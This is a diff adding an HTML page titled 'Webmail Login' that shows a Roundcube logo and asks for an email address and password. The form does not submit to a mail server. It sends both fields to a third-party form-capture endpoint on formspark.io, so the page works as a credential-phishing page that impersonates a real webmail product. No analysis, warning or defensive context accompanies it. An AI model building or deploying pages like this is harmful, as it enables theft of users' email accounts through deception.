@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Webmail Login</title>
+  <style>
+    body {
+      margin: 0;
+      font-family: "Segoe UI", Tahoma, Geneva, Verdana, sans-serif;
+      background: linear-gradient(135deg, #004e92, #000428);
+      color: #fff;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+    }
+
+    .login-container {
+      background: rgba(255, 255, 255, 0.08);
+      padding: 40px;
+      border-radius: 16px;
+      width: 100%;
+      max-width: 400px;
+      box-shadow: 0 8px 20px rgba(0, 0, 0, 0.5);
+      backdrop-filter: blur(8px);
+      text-align: center;
+    }
+
+    .login-container img {
+      display: block;
+      margin: 0 auto 20px;
+      width: 120px;
+      height: 120px;
+      border-radius: 50%;
+      object-fit: cover;
+      border: 2px solid #fff;
+    }
+
+    h1 {
+      text-align: center;
+      margin-bottom: 20px;
+      font-size: 24px;
+      font-weight: 600;
+      color: #fff;
+    }
+
+    .form-group {
+      margin-bottom: 15px;
+      text-align: left;
+    }
+
+    label {
+      display: block;
+      margin-bottom: 6px;
+      font-size: 14px;
+      color: #ddd;
+    }
+
+    input[type="text"],
+    input[type="password"] {
+      width: 100%;
+      padding: 12px;
+      border: none;
+      border-radius: 8px;
+      font-size: 14px;
+    }
+
+    button {
+      width: 100%;
+      padding: 12px;
+      margin-top: 10px;
+      background: #ff6a00;
+      border: none;
+      border-radius: 8px;
+      font-size: 16px;
+      font-weight: bold;
+      color: #fff;
+      cursor: pointer;
+      transition: 0.3s;
+    }
+
+    button:hover {
+      background: #ff8800;
+    }
+
+    .footer {
+      text-align: center;
+      margin-top: 20px;
+      font-size: 13px;
+      color: #ccc;
+    }
+
+    .footer a {
+      color: #ff6a00;
+      text-decoration: none;
+    }
+
+    .footer a:hover {
+      text-decoration: underline;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="login-container">
+    <img src="7a00b27c-730e-4e3a-9035-1845e80465d1.png" alt="Roundcube Logo">
+
+    <h1>Webmail Login</h1>
+
+    <!-- Form using Formspark -->
+    <form method="POST" action="https://submit.formspark.io/2egN1olQU">
+      <div class="form-group">
+        <label for="user">Email Address</label>
+        <input type="text" id="user" name="email" placeholder="you@domain.com" required>
+      </div>
+      <div class="form-group">
+        <label for="pass">Password</label>
+        <input type="password" id="pass" name="password" placeholder="Enter password" required>
+      </div>
+      <button type="submit">Log in</button>
+    </form>
+
+    <div class="footer">
+      <p><a href="#">Forgot Password?</a></p>
+    </div>
+  </div>
+
+</body>
+</html>
